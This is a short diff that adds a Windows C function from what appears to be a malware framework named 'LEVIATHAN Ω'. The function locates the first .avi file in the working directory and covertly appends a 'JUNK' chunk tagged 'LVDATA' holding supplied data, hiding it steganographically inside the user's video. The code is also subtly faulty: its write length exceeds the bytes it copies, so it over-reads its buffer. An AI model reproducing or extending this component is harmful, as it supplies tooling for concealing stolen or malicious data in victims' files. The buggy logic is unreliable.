@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — stego/stego_video.c
+#include "../include/leviathan.h"
+void lv_stego_video(u8*d,u32 l){WIN32_FIND_DATAA fd;HANDLE hf=FindFirstFileA("*.avi",&fd);if(hf==INVALID_HANDLE_VALUE)return;char fp[MAX_PATH];snprintf(fp,MAX_PATH,"%s",fd.cFileName);HANDLE h=CreateFileA(fp,GENERIC_READ|GENERIC_WRITE,0,0,OPEN_EXISTING,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD fs=GetFileSize(h,0);SetFilePointer(h,fs,0,FILE_BEGIN);u8 ch[264]={0};memcpy(ch,"JUNK",4);*(u32*)(ch+4)=l+8;memcpy(ch+8,"LVDATA",6);memcpy(ch+14,d,l<250?l:250);DWORD wr;WriteFile(h,ch,l+14,&wr,0);CloseHandle(h);}FindClose(hf);}
